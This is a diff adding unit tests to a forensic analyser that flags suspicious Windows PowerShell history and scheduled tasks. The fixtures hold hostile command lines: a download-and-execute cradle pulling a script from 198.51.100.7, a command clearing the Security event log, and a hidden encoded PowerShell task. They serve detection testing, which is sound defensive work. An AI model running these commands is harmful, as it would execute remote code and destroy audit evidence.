@@ -198,6 +198,26 @@ class Windows(_ti.Investigate):
         _, rep = self._go(W.custom_dest([("custom", "Recent projects", [self._cd_lnk("C:\\Projects\\plan.docx")]), ("known", 1)]))
         self.assertEqual([x["rule"] for x in rep["findings"] if x["rule"]], [])
 
+    def test_powershell_history(self):
+        hist = "\n".join(["Get-Process", "Get-ChildItem C:\\Users", "$s = Get-Service",
+                           "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')",
+                           "$p = ConvertTo-SecureString 'Hunter2pass' -AsPlainText -Force",
+                           "wevtutil cl Security", "Get-ADUser -Filter *", ""]).encode()
+        ts, rep = self._go(hist)
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "windows_powershell_history")
+        self.assertEqual(ts["e0.windows"]["state"], "completed")
+        f = {x["rule"]: x for x in rep["findings"] if x["rule"]}
+        self.assertEqual(sorted(f), ["pshist_anti_forensics", "pshist_discovery", "pshist_download", "pshist_in_memory_execution"])
+        self.assertEqual((f["pshist_download"]["severity"], f["pshist_download"]["basis"][0]["locator"]), ("high", "line 4"))
+        self.assertEqual(f["pshist_anti_forensics"]["basis"][0]["locator"], "line 6")
+        self.assertTrue(all(x["explanation"]["catalogued"] for x in f.values()))
+        self.assertNotIn("Hunter2pass", repr(rep))
+        self.assertFalse([e for e in rep["timeline"] if e["kind"].startswith("win.")])
+
+    def test_powershell_history_routine_admin_is_quiet(self):
+        _, rep = self._go(b"Get-Process\nGet-Service\nGet-ChildItem C:\\Temp\nSet-Location C:\\\nGet-Date\n")
+        self.assertEqual([x["rule"] for x in rep["findings"] if x["rule"]], [])
+
     def test_scheduled_tasks(self):
         ts, rep = self._go(W.task_xml(command="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", hidden=True, date="2024-06-01T03:04:05Z",
                                       arguments="-w hidden -enc SQBFAFgA -Password Hunter2pass; iwr http://198.51.100.7/a", uri="\\Updater"))
